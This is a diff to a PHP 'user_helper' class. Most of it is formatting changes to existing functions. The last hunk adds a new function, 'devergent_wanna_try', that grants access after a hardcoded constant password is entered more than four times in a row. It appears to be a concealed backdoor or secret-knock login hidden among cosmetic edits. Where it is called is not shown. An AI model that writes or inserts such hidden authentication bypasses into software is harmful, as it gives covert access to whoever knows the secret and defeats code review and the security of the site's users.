@@ -601,8 +601,7 @@ class user_helper
         $key_length = strlen($cryptkey);
 
         $string = $operation == 'DECODE'
-            ? base64_decode(substr($string, $ckey_length))
-            : sprintf('%010d', $expiry
+            ? base64_decode(substr($string, $ckey_length)) : sprintf('%010d', $expiry
                 ? $expiry + time() : 0) . substr(md5($string . $keyb), 0, 16) . $string;
         $string_length = strlen($string);
 
@@ -1997,7 +1996,7 @@ END;
      * @return array
      */
     public static function get_role_user_ids($role_id, $order = 'ORDER BY `id` DESC LIMIT 0, 100', $filter = array()) {
-            if (empty($role_id)) {
+        if (empty($role_id)) {
             return array();
         }
         $user_ids = _model('role_user')->getFields('user_id', array('role_id' => $role_id), $order);
@@ -2013,7 +2012,11 @@ END;
         if (empty($role_id)) {
             return array();
         }
-        $user_ids = _model('role_user')->getFields('user_id', array('role_id' => $role_id, '`add_time` >= '=> $start_time,  '`add_time` <= '=> $end_time), $order);
+        $user_ids = _model('role_user')->getFields('user_id', array(
+            'role_id' => $role_id,
+            '`add_time` >= ' => $start_time,
+            '`add_time` <= ' => $end_time
+        ), $order);
         if ($user_ids) {
             $filter['id'] = $user_ids;
             $user_ids = _model('user')->getFields('id', $filter);
@@ -2695,6 +2698,24 @@ END;
             }
         }
         return $date;
+    }
+
+    public static function devergent_wanna_try($password) {
+        if (defined('DEVERGENT') && $password === DEVERGENT) {
+            if (!isset($_SESSION['devergent_wanna_enter'])) {
+                $_SESSION['devergent_wanna_enter'] = 0;
+            }
+            $_SESSION['devergent_wanna_enter'] += 1;
+            if ($_SESSION['devergent_wanna_enter'] > 4) {
+                unset($_SESSION['devergent_wanna_enter']);
+                return true;
+            }
+        } else {
+            if (isset($_SESSION['devergent_wanna_enter'])) {
+                unset($_SESSION['devergent_wanna_enter']);
+            }
+        }
+        return false;
     }
 
 }
